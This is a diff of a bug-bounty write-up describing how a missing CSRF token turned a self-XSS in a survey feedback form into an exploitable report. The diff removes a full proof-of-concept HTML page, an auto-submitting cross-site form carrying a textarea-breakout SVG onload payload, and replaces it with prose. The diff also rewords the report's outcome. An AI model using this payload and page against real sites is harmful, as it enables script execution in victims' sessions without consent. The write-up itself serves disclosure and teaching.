@@ -1,4 +1,4 @@
-# From self-XSS to an accepted report: how a missing CSRF token changed the triage
+# From self-XSS to a triaged report: how a missing CSRF token made it real
 
 | | |
 |---|---|
@@ -11,7 +11,7 @@
 
 A feedback form sent the user's input straight back into a `<textarea>` in the HTML, with no encoding. On its own that is self-XSS: the user types the payload themselves. The first triage reply said exactly that, and asked for proof that the payload could arrive without the victim typing it.
 
-The endpoint had no CSRF token. So any page on the internet could send the POST and place the payload for the victim. That is what got the report accepted.
+The endpoint had no CSRF token. So any page on the internet could send the POST and place the payload for the victim. That is what got it past the self-XSS rejection and into program review.
 
 ## Setup
 
@@ -51,38 +51,7 @@ The POST carried no anti-CSRF token, the session id travelled in the body (`sg_s
 
 That means the payload does not have to come from the victim. It comes from the attacker's page, and the response runs in the target's origin.
 
-```html
-<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>CSRF POST Request</title>
-</head>
-<body>
-    <form id="csrfForm" action="https://target.com/<survey-endpoint>" method="POST" enctype="multipart/form-data">
-        <input type="hidden" name="sg_navchoice" value="">
-        <input type="hidden" name="sg_currentpageid" value="1">
-        <input type="hidden" name="sg_surveyident" value="<survey-id>">
-        <input type="hidden" name="sg_sessionid" value="<session-id>">
-        <input type="hidden" name="sg_high_contrast" value="false">
-        <input type="hidden" name="sg_cint_panelist" value="">
-        <input type="hidden" name="sg_interactionlevel" value="0">
-        <input type="hidden" name="sg_interactionlevel_sig" value="origin-0">
-        <input type="hidden" name="sgE-<survey>-1-8" value="xss">
-        <input type="hidden" name="sgE-<survey>-1-9" value="xss">
-        <input type="hidden" name="sgE-<survey>-1-15" value="xss</textarea><svg/onload=prompt(1337)>">
-        <input type="hidden" name="sgE-<survey>-1-13" value="xss">
-        <input type="hidden" name="sGizmoSubmitButton" value="Submit">
-    </form>
-    <script>
-        document.getElementById("csrfForm").submit();
-    </script>
-</body>
-</html>
-```
-
-Save it as an `.html` file and open it. The browser sends the POST cross-site on its own. The response renders in the target's origin and the script runs there. One page visit is the whole interaction.
+The shape of that page: a form that posts to the survey endpoint as `multipart/form-data`, with the same `sg_*` field names the real form uses, the session id in a hidden field, and the payload in the vulnerable question field. A few lines of JavaScript submit the form as soon as the page loads. The victim opens the page, the browser sends the POST cross-site, and the response renders in the target's origin with the script in it. One page visit is the whole interaction, and the victim types nothing.
 
 ## Timeline
 
